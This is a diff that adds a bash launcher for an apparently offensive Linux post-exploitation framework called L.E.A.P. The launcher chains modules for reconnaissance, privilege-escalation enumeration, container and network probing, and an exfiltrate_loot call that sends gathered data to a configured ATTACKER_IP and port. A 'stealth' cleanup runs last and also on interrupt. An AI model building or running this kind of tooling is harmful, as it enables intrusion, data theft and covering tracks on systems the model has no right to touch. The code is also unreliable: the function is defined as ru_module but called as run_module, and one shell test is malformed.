@@ -1,0 +1,71 @@
+#! /bin/bash
+
+trap 'run_module stealth; exit' SIGINT SIGTERM
+
+source core/utils
+source core/env_prep
+
+VERSION="1.1.0"
+ATTACKER_IP="10.10.10.10" #Your IP Address
+ATTACKER_PORT="8080"
+
+banner() {
+    echo -e "\e[32m"
+    echo "  _      ______          _____  "
+    echo " | |    |  ____|   /\   |  __ \ "
+    echo " | |    | |__     /  \  | |__) |"
+    echo " | |    |  __|   / /\ \ |  ___/ "
+    echo " | |____| |____ / ____ \| |     "
+    echo " |______|______/_/    \_\_|     "
+    echo -e "   Linux Enumeration & Persistence Framework v$VERSION\e[0m\n"
+}
+
+usage(){
+	echo "Usage: $0 [options]"
+	echo "  -a    Run ALL modules (Full Lifecycle)"
+	echo "  -r    Run Reconnaissance only"
+    	echo "  -e    Run Enumeration (PrivEsc) only"
+    	echo "  -c    Run Container checks only"
+    	echo "  -n    Run Network Audit only"
+    	echo "  -x    Exfiltrate collected data and Exit"
+    	echo "  -s    Stealth Cleanup (CAUTION: Run last)"
+    	exit 1
+}
+
+ru_module(){
+	local mod=$1
+	echo -e "\e[34m[*] Loading Module: $mod\e[0m"
+	if [ -f "modules/$mod" ]; then
+		source "modules/$mod"
+	else
+		echo -e "\e[31m[!] ERROR: module/$mod not found.\e[0m"
+	fi
+}
+
+if [$# -eq 0 ]; then usage; fi
+
+banner
+prep_env
+check_dependencies
+
+while getopts "arecnxs" opt; do
+	case $opt in
+		r) run_module "recon" ;;
+		e) run_module "enum" ;;
+		c) run_module "container" ;;
+		n) run_module "network" ;;
+		x) exfiltrate_loot "$ATTACKER_IP" "$ATTACKER_PORT" ;;
+		s) run_module "stealth" ;;
+		a)
+			run_module "recon"
+			run_module "enum"
+			run_module "network"
+			run_module "container"
+			exfiltrate_loot "$ATTACKER_IP" "$ATTACKER_PORT"
+			run_module "stealth"
+			;;
+		*) usage ;;
+	esac
+done
+echo -e "\n\e[32m[+] L.E.A.P. Execution Cycle Finished.\e[0m"
+
